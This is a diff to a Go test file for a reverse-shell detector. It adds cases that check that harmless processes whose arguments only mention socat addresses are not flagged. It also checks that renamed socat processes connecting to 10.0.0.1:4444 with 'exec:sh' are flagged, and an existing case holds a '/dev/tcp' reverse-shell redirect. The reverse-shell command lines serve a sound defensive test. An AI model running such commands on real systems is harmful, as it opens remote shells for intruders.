@@ -420,6 +420,20 @@ func TestDetectReverseShells(t *testing.T) {
 		// /dev/tcp is a shell builtin: a redirect anywhere on the command line
 		// counts, also in a positional argument (see reverseShellAnywhere).
 		{name: "/dev/tcp in a positional arg stays flagged", processes: []Process{argvProcess("bash", "bash", "-c", `eval "$1"`, "_", "exec 3<>/dev/tcp/10.0.0.1/4444")}, wantCount: 1},
+		// A renamed socat is read from argv words, and an argv word can carry
+		// spaces: only a word that is a socat address on its own is one, so
+		// text that mentions an address does not make a reverse shell.
+		{name: "log text naming a socat address", processes: []Process{argvProcess("logger", "logger", "system: worker started", "listening on tcp:localhost:8080")}, wantCount: 0},
+		{name: "printf text naming a socat address", processes: []Process{argvProcess("printf", "/usr/bin/printf", "system: %s\n", "db at tcp:db.internal:5432")}, wantCount: 0},
+		{name: "notification text starting with a socat address", processes: []Process{argvProcess("notify-send", "notify-send", "System: deploy done", "tcp:api.example.com:443 is up")}, wantCount: 0},
+		{name: "multi-line argument starting with a socat address", processes: []Process{argvProcess("notify-send", "notify-send", "System: deploy done", "tcp:api.example.com:443\nup")}, wantCount: 0},
+		{name: "json argument naming a socat address", processes: []Process{argvProcess("logger", "logger", "system: worker started", `{"endpoint":"tcp:1.2.3.4:4444"}`)}, wantCount: 0},
+		{name: "node args reading as socat addresses", processes: []Process{argvProcess("node", "node", "exec: run", "tcp:a.example:80 x")}, wantCount: 0},
+		{name: "rg search text naming a socat address", processes: []Process{argvProcess("rg", "rg", "-n", "EXEC:", "docs/socat tcp:10.0.0.1:4444 notes.md")}, wantCount: 0},
+		// A renamed socat keeps matching: the address word and the EXEC: one.
+		{name: "renamed socat as argv", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444", "exec:sh -i")}, wantCount: 1},
+		{name: "renamed socat with the EXEC: address first", processes: []Process{argvProcess("x", "/tmp/x", "exec:sh", "tcp:10.0.0.1:4444")}, wantCount: 1},
+		{name: "renamed socat with address options", processes: []Process{argvProcess("x", "/tmp/x", "tcp:10.0.0.1:4444,reuseaddr", "exec:sh")}, wantCount: 1},
 	}
 
 	for _, tt := range tests {
